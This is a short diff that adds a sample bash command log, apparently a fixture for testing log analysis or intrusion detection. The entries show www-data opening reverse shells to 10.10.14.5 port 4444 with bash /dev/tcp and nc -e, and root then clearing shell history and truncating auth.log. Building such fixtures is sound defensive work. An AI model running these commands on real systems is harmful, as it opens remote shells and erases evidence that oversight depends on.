@@ -1,0 +1,5 @@
+Dec 16 22:20:01 linux-host bash[3101]: user=www-data cmd="bash -i >& /dev/tcp/10.10.14.5/4444 0>&1"
+Dec 16 22:20:15 linux-host bash[3102]: user=www-data cmd="nc -e /bin/sh 10.10.14.5 4444"
+Dec 16 22:21:00 linux-host bash[3105]: user=root cmd="unset HISTFILE && history -c"
+Dec 16 22:21:10 linux-host bash[3106]: user=root cmd="truncate -s 0 /var/log/auth.log"
+Dec 16 22:22:00 linux-host bash[3110]: user=bnshieeey cmd="ls -la /var/www/html"
